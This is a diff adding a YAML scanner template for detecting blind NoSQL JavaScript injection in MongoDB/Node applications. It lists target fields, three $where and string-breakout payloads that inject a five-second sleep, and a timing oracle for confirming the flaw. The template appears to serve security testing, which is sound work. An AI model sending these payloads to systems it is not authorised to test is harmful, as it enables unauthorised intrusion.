@@ -1,0 +1,41 @@
+id: nosqli-where-js-timing
+vuln_class: nosqli
+title: Blind NoSQL JS injection confirmed by a server-side delay
+tech_signature:
+  surface:
+  - search
+  - filter
+  - query
+  - id
+  - user
+  - where
+  backend:
+  - mongo
+  - mongodb
+  - nosql
+  - node
+injection_points:
+- in: json-body
+  field: search|filter|query|$where
+- in: query-param
+  field: search|q|filter
+payloads:
+- '{"$where":"sleep(5000)||true"}'
+- ''';sleep(5000);var x='''
+- '{"$where":"function(){sleep(5000);return true;}"}'
+mutations:
+- url-encode
+oracle:
+  type: timing-blind
+  signal: the response is delayed by the injected sleep (~5s) when the JS expression
+    is evaluated server-side, and a control without sleep returns promptly
+  detect:
+    delay_seconds: 5
+    baseline_fast: true
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: payloadsallthethings
+  ref: NoSQL Injection/README.md
